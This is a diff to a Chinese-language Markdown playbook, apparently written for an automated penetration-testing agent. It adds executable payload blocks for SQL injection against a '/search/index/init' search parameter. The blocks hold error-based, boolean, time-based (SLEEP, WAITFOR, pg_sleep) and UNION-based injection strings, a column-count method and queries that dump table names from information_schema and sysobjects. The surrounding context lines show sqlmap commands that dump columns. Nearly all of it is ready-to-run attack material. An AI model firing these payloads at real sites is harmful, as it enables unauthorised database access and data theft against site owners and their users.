@@ -243,3 +243,35 @@ sqlmap ... -D db --tables
 sqlmap ... -D db -T tbl --columns
 sqlmap ... -D db -T tbl -C c1,c2 --dump
 ```
+
+## 附：可执行块（块级加载器按 ``` payload id= 直接注入）
+
+```payload id=sqli-error
+call: http_fuzz(url="/search/index/init", param="q", payloads=["'","\"","')","1' AND '1'='1","1' AND '1'='2"], oracle="error")
+'  → 观察报错回显：MySQL "You have an error in your SQL syntax"；MSSQL "Unclosed quotation mark"；Oracle "ORA-00942"
+")  ''')  ')  → 试探括号/引号拼接层级
+1' AND '1'='1   vs   1' AND '1'='2  → 布尔差异
+> oracle: 页面出现数据库报错原文，或两次响应长度/内容存在稳定差异
+```
+
+```payload id=sqli-time
+call: http_fuzz(url="/search/index/init", param="q", payloads=["1' AND SLEEP(5)-- -"], oracle="time", baseline="1")
+MySQL:      1' AND SLEEP(5)-- -      |  1' AND (SELECT 5 FROM (SELECT SLEEP(5))a)-- -
+MSSQL:      1'; WAITFOR DELAY '0:0:5'-- -
+PostgreSQL: 1'; SELECT pg_sleep(5)-- -
+> oracle: 相对基线延迟 >=4.5s（先发一次同结构无 sleep 请求作基线，排除网络抖动）
+```
+
+```payload id=sqli-union
+call: http_fuzz(url="/search/index/init", param="q", payloads=["1' ORDER BY 1-- -","1' ORDER BY 5-- -","1' UNION SELECT 1,2,3-- -"], oracle="diff")
+1' ORDER BY 1-- -   → 递增 N 直到报错，得到列数
+1' UNION SELECT 1,2,3-- -   → 定位回显列
+> oracle: 页面上出现自己写入的数字/字符串（即回显列位置）
+```
+
+```payload id=sqli-data
+MySQL: 1' UNION SELECT table_name,2 FROM information_schema.tables-- -
+MSSQL: 1' UNION SELECT name,2 FROM sysobjects-- -
+> oracle: 返回库表名；或 database(), user() 回显
+> false-positive: WAF 拦截页([error] 安全验证失败)、统一 200 错误页
+```
